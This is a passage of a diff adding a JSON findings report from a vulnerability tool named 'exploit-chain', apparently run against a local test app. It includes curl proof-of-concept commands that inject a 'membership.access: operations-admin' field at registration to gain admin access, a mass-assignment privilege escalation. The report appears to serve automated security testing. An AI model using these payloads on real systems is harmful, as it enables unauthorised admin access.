+          "body_preview": "{\"mode\":\"operations_admin\",\"scope\":\"workspace:operations\",\"message\":\"Operations overview available\"}",
+          "discovered_references": [],
+          "flag_pattern": false,
+          "assertions": [
+            {
+              "name": "status",
+              "passed": true,
+              "strength": "weak"
+            },
+            {
+              "name": "body_differs_from_unauthenticated",
+              "passed": true,
+              "strength": "strong"
+            }
+          ],
+          "unauthenticated_baseline": {
+            "status_code": 401,
+            "body_length": 28
+          },
+          "confirmation_ok": true,
+          "confirmation_reason": "body_differs_from_unauthenticated:True, json_equals 'mode':True, json_equals 'scope':True",
+          "confirmation_assertions": [
+            {
+              "name": "json_equals",
+              "passed": true,
+              "strength": "strong"
+            },
+            {
+              "name": "body_differs_from_unauthenticated",
+              "passed": true,
+              "strength": "strong"
+            }
+          ]
+        }
+      ],
+      "oracle_evidence": [],
+      "confidence": 0.0,
+      "source": "deterministic_contract",
+      "extracted_context": {},
+      "principal_context": {},
+      "assertion_strengths": [
+        {
+          "name": "status_in",
+          "passed": true,
+          "strength": "weak",
+          "scope": "step",
+          "event_index": 1
+        },
+        {
+          "name": "json_equals",
+          "passed": true,
+          "strength": "strong",
+          "scope": "step",
+          "event_index": 1
+        },
+        {
+          "name": "status_in",
+          "passed": true,
+          "strength": "weak",
+          "scope": "step",
+          "event_index": 2
+        },
+        {
+          "name": "json_has",
+          "passed": true,
+          "strength": "medium",
+          "scope": "step",
+          "event_index": 2
+        },
+        {
+          "name": "status",
+          "passed": true,
+          "strength": "weak",
+          "scope": "step",
+          "event_index": 4
+        },
+        {
+          "name": "body_differs_from_unauthenticated",
+          "passed": true,
+          "strength": "strong",
+          "scope": "step",
+          "event_index": 4
+        },
+        {
+          "name": "json_equals",
+          "passed": true,
+          "strength": "strong",
+          "scope": "confirmation",
+          "event_index": 4
+        },
+        {
+          "name": "body_differs_from_unauthenticated",
+          "passed": true,
+          "strength": "strong",
+          "scope": "confirmation",
+          "event_index": 4
+        }
+      ],
+      "evidence_grade": "E2",
+      "verification_state": "verified",
+      "evidence_review_requirements": [],
+      "rag_context": {},
+      "human_review": {},
+      "validation_control": {
+        "status": "approved_automated",
+        "action": "auto_approve",
+        "reason_code": "in_scope_bounded_plan",
+        "reviewed_at": "2026-12-23T04:29:48.821581+00:00",
+        "steps": [
+          {
+            "hypothesis_id": "H-001",
+            "step_index": 1,
+            "action": "auto_approve",
+            "reason_code": "in_scope_bounded_step",
+            "reviewed_at": "2026-12-23T04:29:48.821808+00:00"
+          },
+          {
+            "hypothesis_id": "H-001",
+            "step_index": 2,
+            "action": "auto_approve",
+            "reason_code": "in_scope_bounded_step",
+            "reviewed_at": "2026-12-23T04:29:48.824882+00:00"
+          },
+          {
+            "hypothesis_id": "H-001",
+            "step_index": 3,
+            "action": "auto_approve",
+            "reason_code": "in_scope_bounded_step",
+            "reviewed_at": "2026-12-23T04:29:49.031620+00:00"
+          }
+        ],
+        "hypothesis_id": "H-001",
+        "approval_mode": "automated_scope_preflight"
+      },
+      "react_trace": [
+        {
+          "event": "deterministic_contract_match",
+          "contract_id": "mass-assignment-admin-v1",
+          "operation_evidence": [
+            {
+              "operation_id": "O-8eb6e118a3bf",
+              "route": "/members/enroll",
+              "method": "POST",
+              "source": "katana_html",
+              "request_fields": [
+                "handle",
+                "membership.access",
+                "passphrase"
+              ],
+              "response_fields": [],
+              "status": null,
+              "authentication_state": "unknown",
+              "operation_role": null,
+              "field_semantics": {}
+            },
+            {
+              "operation_id": "O-32b6eeba92d3",
+              "route": "/identity/sessions",
+              "method": "POST",
+              "source": "katana_html",
+              "request_fields": [
+                "handle",
+                "passphrase"
+              ],
+              "response_fields": [],
+              "status": null,
+              "authentication_state": "unknown",
+              "operation_role": null,
+              "field_semantics": {}
+            },
+            {
+              "operation_id": "O-7a94022dcc3a",
+              "route": "/workspace/operations/overview",
+              "method": "GET",
+              "source": "katana",
+              "request_fields": [],
+              "response_fields": [
+                "error"
+              ],
+              "status": 401,
+              "authentication_state": "denied",
+              "operation_role": null,
+              "field_semantics": {}
+            }
+          ]
+        }
+      ],
+      "curl_pocs": [
+        "curl -s -i -X POST http://127.0.0.1:54647/members/enroll \\\n        -H 'Content-Type: application/json' \\\n        --data '{\"handle\": \"{{reg_username}}\", \"passphrase\": \"{{reg_pass}}\", \"membership.access\": \"operations-admin\"}'",
+        "curl -s -i -X POST http://127.0.0.1:54647/identity/sessions \\\n        -H 'Content-Type: application/json' \\\n        --data '{\"handle\": \"{{reg_username}}\", \"passphrase\": \"{{reg_pass}}\"}'",
+        "curl -s -i -X GET http://127.0.0.1:54647/workspace/operations/overview \\\n        -H 'Authorization: Session {{token}}'"
+      ]
+    }
+  ],
+  "report_schema_version": 1,
+  "tool": "exploit-chain",
+  "tool_version": "0.2.0",
+  "created_at": "2026-12-23T04:29:49.457045+00:00",
+  "conclusion_policy": {
+    "observed": "Directly recorded by a configured collector.",
+    "reported": "Supplied by an external report or operator.",
+    "inferred": "A proposed interpretation that still needs review.",
+    "corroborated": "Supported by independent evidence with traceable provenance.",
+    "contradicted": "Conflicts with another recorded item.",
+    "unknown": "The available evidence does not establish the claim."
+  }
+}
